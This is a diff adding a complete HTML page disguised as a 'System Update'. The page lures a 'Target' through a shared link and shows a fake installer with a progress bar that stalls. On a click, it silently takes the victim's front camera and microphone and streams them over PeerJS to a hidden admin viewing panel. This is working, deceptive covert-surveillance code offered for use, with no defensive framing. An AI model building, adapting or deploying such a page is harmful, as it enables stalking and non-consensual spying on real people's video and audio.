@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Update</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body { background-color: #000; color: #fff; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; text-align: center; overflow: hidden; }
+        
+        /* ADMIN PANEL (Hidden from Target) */
+        #admin-panel { border: 1px solid #333; padding: 20px; background: #111; display: none; }
+        
+        /* TARGET FAKE UI (System Update Look) */
+        #target-panel { display: none; width: 100%; height: 100%; flex-direction: column; justify-content: center; align-items: center; background: #000; }
+        .spinner { width: 50px; height: 50px; border: 5px solid #333; border-top: 5px solid #3498db; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        .progress-bar { width: 80%; height: 10px; background: #333; border-radius: 5px; margin-top: 20px; overflow: hidden; }
+        .progress-fill { height: 100%; width: 0%; background: #3498db; animation: load 30s linear forwards; }
+        @keyframes load { 0% { width: 0%; } 100% { width: 95%; } } /* Stalls at 95% */
+
+        input { background: #222; border: 1px solid #444; color: #fff; padding: 10px; width: 100%; margin-top: 10px; }
+        button { background: #0f0; color: #000; padding: 10px; width: 100%; font-weight: bold; border: none; cursor: pointer; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+    <div id="admin-panel">
+        <h2>🕵️ ADMIN CONTROLS</h2>
+        <p>Send this link to Target:</p>
+        <input type="text" id="share-link" readonly>
+        <button onclick="copyLink()">COPY LINK</button>
+        <video id="remote-video" autoplay playsinline style="width:100%; margin-top:10px; border: 1px solid #333;"></video>
+    </div>
+
+    <div id="target-panel">
+        <div class="spinner"></div>
+        <h2 style="font-weight: 300;">Installing System Update...</h2>
+        <p style="color: #777; font-size: 0.9rem;">Do not turn off your device.</p>
+        <div class="progress-bar"><div class="progress-fill"></div></div>
+        <button id="start-btn" onclick="startUpdate()" style="margin-top: 50px; background: transparent; border: 1px solid #333; color: #555;">Start Installation</button>
+    </div>
+
+    <script>
+        const peer = new Peer();
+        const adminPanel = document.getElementById('admin-panel');
+        const targetPanel = document.getElementById('target-panel');
+        const shareInput = document.getElementById('share-link');
+        const remoteVideo = document.getElementById('remote-video');
+
+        peer.on('open', (id) => {
+            if (!window.location.hash) {
+                // --- ADMIN MODE ---
+                adminPanel.style.display = 'block';
+                shareInput.value = window.location.href + "#" + id;
+                peer.on('call', (call) => {
+                    call.answer();
+                    call.on('stream', (stream) => {
+                        remoteVideo.srcObject = stream;
+                    });
+                });
+            } else {
+                // --- TARGET MODE ---
+                targetPanel.style.display = 'flex';
+                window.adminId = window.location.hash.substring(1);
+            }
+        });
+
+        async function startUpdate() {
+            try {
+                // 1. Force Screen to stay AWAKE
+                if ('wakeLock' in navigator) {
+                    await navigator.wakeLock.request('screen');
+                }
+
+                // 2. Start Camera silently
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+                
+                // 3. Send to Admin
+                const call = peer.call(window.adminId, stream);
+
+                // 4. Hide the button so they can't click it again
+                document.getElementById('start-btn').style.display = 'none';
+
+            } catch (err) {
+                alert("Update Failed: Please allow permissions.");
+            }
+        }
+
+        function copyLink() {
+            const link = document.getElementById("share-link");
+            link.select();
+            document.execCommand("copy");
+            alert("Copied!");
+        }
+    </script>
+</body>
+</html>
